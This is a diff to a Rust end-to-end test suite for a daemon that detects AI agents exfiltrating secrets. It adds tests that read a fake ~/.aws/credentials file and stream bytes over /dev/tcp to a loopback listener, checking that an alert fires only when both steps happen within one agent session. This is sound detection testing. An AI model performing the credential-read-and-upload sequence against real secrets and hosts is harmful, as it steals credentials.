@@ -60,7 +60,14 @@ struct Daemon {
 impl Daemon {
     /// Start the monitor with every path redirected into `dir`, and wait until it serves.
     fn start(dir: &Path) -> Self {
+        Self::start_with(dir, 6_000, |_| {})
+    }
+
+    /// The same, with a lifetime and a way to put files in the fake home before the sensors
+    /// attach (T-205: the secret watcher only sees directories that exist at start).
+    fn start_with(dir: &Path, run_ms: u64, setup: impl FnOnce(&Path)) -> Self {
         let home = fake_home(dir);
+        setup(&home);
         let socket = dir.join("daemon.sock");
         let data = dir.join("data");
         let child = Command::new(env!("CARGO_BIN_EXE_agenthoundd"))
@@ -68,7 +75,7 @@ impl Daemon {
             .env("XDG_DATA_HOME", &data)
             .env("XDG_CONFIG_HOME", dir.join("config"))
             .env("AGENTHOUNDD_SOCKET", &socket)
-            .env("AGENTHOUNDD_RUN_MS", "6000")
+            .env("AGENTHOUNDD_RUN_MS", run_ms.to_string())
             .env_remove("RUST_BACKTRACE")
             .stdout(Stdio::null())
             .stderr(Stdio::piped())
@@ -183,5 +190,215 @@ fn e2e_an_unchanged_home_writes_nothing() {
     let text = daemon.alerts();
     assert!(text.is_empty(), "an unchanged home wrote an alert: {text}");
 
+    let _ = fs::remove_dir_all(&dir);
+}
+
+// ---------------------------------------------------------------------------
+// T-205 — AI-EXF-014 end to end (§3.3)
+// ---------------------------------------------------------------------------
+
+const DAY: i64 = 86_400;
+
+/// The two exfil tests watch the same machine: one daemon would see the other's agent line and
+/// its sockets, so they take turns.
+static EXFIL_TESTS: std::sync::Mutex<()> = std::sync::Mutex::new(());
+
+/// §2's table needs seven days of observation before "first seen" can fire; the test walks the
+/// clock back eight days in the store the daemon is about to open, never the rule.
+fn seed_first_seen(dir: &Path) {
+    let store = agenthound_core::Store::open(dir.join("data").join("agenthound").join("events.db"))
+        .expect("open the store the daemon will use");
+    let now = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .unwrap()
+        .as_secs() as i64;
+    store
+        .destination_observation_start(now - 8 * DAY)
+        .expect("seed the observation start");
+}
+
+/// A local listener that acknowledges what it is sent, so the sender's socket counters are real.
+fn listener() -> (
+    u16,
+    std::sync::Arc<std::sync::atomic::AtomicUsize>,
+    std::thread::JoinHandle<()>,
+) {
+    use std::io::Read;
+
+    let socket = std::net::TcpListener::bind("127.0.0.1:0").expect("bind a loopback listener");
+    let port = socket.local_addr().unwrap().port();
+    let received = std::sync::Arc::new(std::sync::atomic::AtomicUsize::new(0));
+    let counter = std::sync::Arc::clone(&received);
+    let handle = std::thread::spawn(move || {
+        if let Ok((mut stream, _)) = socket.accept() {
+            let mut buf = [0u8; 4096];
+            while let Ok(read) = stream.read(&mut buf) {
+                if read == 0 {
+                    break;
+                }
+                counter.fetch_add(read, std::sync::atomic::Ordering::SeqCst);
+            }
+        }
+    });
+    (port, received, handle)
+}
+
+/// A shell under `name`, so the tree the daemon sees has the `comm` the test is about.
+fn shell(dir: &Path, name: &str) -> PathBuf {
+    use std::os::unix::fs::PermissionsExt;
+    let path = dir.join(name);
+    fs::copy("/bin/bash", &path).expect("copy the host shell");
+    fs::set_permissions(&path, fs::Permissions::from_mode(0o755)).unwrap();
+    path
+}
+
+/// The fake credential every test here reads.
+fn secret_home(home: &Path) {
+    fs::create_dir_all(home.join(".aws")).unwrap();
+    fs::write(
+        home.join(".aws/credentials"),
+        "[default]\naws_access_key_id = AKIAFAKEKEY\n",
+    )
+    .unwrap();
+}
+
+/// `20 000` bytes to the listener, with the socket held open long enough for a 250 ms sampler.
+fn upload_script(port: u16) -> String {
+    format!("exec 3<>/dev/tcp/127.0.0.1/{port}; head -c 20000 /dev/zero >&3; sleep 2; true")
+}
+
+fn exfil_lines(daemon: &Daemon) -> Vec<String> {
+    daemon
+        .alerts()
+        .lines()
+        .filter(|line| line.contains("AI-EXF-014"))
+        .map(str::to_string)
+        .collect()
+}
+
+/// Positive: a session reads `~/.aws/credentials` and then uploads 20 000 bytes to a first-seen
+/// host — one AI-EXF-014 in `alerts.jsonl`, citing both the read and the upload.
+#[test]
+fn e2e_exfil_a_session_read_then_a_first_seen_upload_is_one_alert() {
+    let _serial = EXFIL_TESTS
+        .lock()
+        .unwrap_or_else(|poisoned| poisoned.into_inner());
+    let dir = temp_dir("exfil");
+    seed_first_seen(&dir);
+    let (port, received, listener) = listener();
+    let daemon = Daemon::start_with(&dir, 26_000, secret_home);
+    let agent = shell(&dir, "claude");
+    // §6.7's dwell is five seconds: the read and the upload have to happen inside the session.
+    let script = format!(
+        "sleep 8; cat $HOME/.aws/credentials >/dev/null; {}",
+        upload_script(port)
+    );
+    let mut child = Command::new(&agent)
+        .args(["-c", &script])
+        .env("HOME", &daemon.home)
+        .stdout(Stdio::null())
+        .stderr(Stdio::null())
+        .spawn()
+        .expect("start the agent");
+
+    let deadline = Instant::now() + Duration::from_secs(20);
+    loop {
+        if !exfil_lines(&daemon).is_empty() {
+            break;
+        }
+        assert!(
+            Instant::now() < deadline,
+            "no AI-EXF-014 reached {}: {:?}",
+            daemon.alert_path.display(),
+            daemon.alerts()
+        );
+        std::thread::sleep(Duration::from_millis(100));
+    }
+    // Give a wrong second firing the chance to appear before counting.
+    std::thread::sleep(Duration::from_millis(800));
+
+    let lines = exfil_lines(&daemon);
+    assert_eq!(
+        lines.len(),
+        1,
+        "one read and one upload is one alert: {lines:?}"
+    );
+    let envelope: serde_yaml::Value =
+        serde_yaml::from_str(&lines[0]).expect("the sink line is JSON");
+    assert_eq!(envelope["rule"]["id"].as_str(), Some("AI-EXF-014"));
+    assert_eq!(envelope["severity"].as_str(), Some("high"));
+    assert_eq!(
+        envelope["evidence"]
+            .as_sequence()
+            .expect("evidence ids")
+            .len(),
+        2,
+        "the envelope cites the read and the upload: {}",
+        lines[0]
+    );
+    assert_eq!(
+        received.load(std::sync::atomic::Ordering::SeqCst),
+        20_000,
+        "the upload really happened"
+    );
+
+    let _ = child.kill();
+    let _ = child.wait();
+    let _ = listener.join();
+    let _ = fs::remove_dir_all(&dir);
+}
+
+/// Negative: the same read and the same upload, but the upload comes from a process outside the
+/// session's line — §3.3 groups by session, so there is no exfiltration alert.
+#[test]
+fn e2e_exfil_an_upload_outside_the_session_is_not_an_alert() {
+    let _serial = EXFIL_TESTS
+        .lock()
+        .unwrap_or_else(|poisoned| poisoned.into_inner());
+    let dir = temp_dir("exfil-outside");
+    seed_first_seen(&dir);
+    let (port, received, listener) = listener();
+    let daemon = Daemon::start_with(&dir, 22_000, secret_home);
+    let agent = shell(&dir, "claude");
+    let stranger = shell(&dir, "strangerx");
+    let mut child = Command::new(&agent)
+        .args(["-c", "sleep 24; true"])
+        .env("HOME", &daemon.home)
+        .stdout(Stdio::null())
+        .stderr(Stdio::null())
+        .spawn()
+        .expect("start the agent");
+
+    // Past the dwell, so the session is open and the read is recorded — by anyone.
+    std::thread::sleep(Duration::from_secs(7));
+    let script = format!(
+        "cat $HOME/.aws/credentials >/dev/null; {}",
+        upload_script(port)
+    );
+    let mut other = Command::new(&stranger)
+        .args(["-c", &script])
+        .env("HOME", &daemon.home)
+        .stdout(Stdio::null())
+        .stderr(Stdio::null())
+        .spawn()
+        .expect("start the stranger");
+    std::thread::sleep(Duration::from_secs(8));
+
+    assert_eq!(
+        received.load(std::sync::atomic::Ordering::SeqCst),
+        20_000,
+        "the stranger's bytes really reached the listener"
+    );
+    let lines = exfil_lines(&daemon);
+    assert!(
+        lines.is_empty(),
+        "a socket outside the session's line cannot complete the pair: {lines:?}"
+    );
+
+    let _ = child.kill();
+    let _ = child.wait();
+    let _ = other.kill();
+    let _ = other.wait();
+    let _ = listener.join();
     let _ = fs::remove_dir_all(&dir);
 }
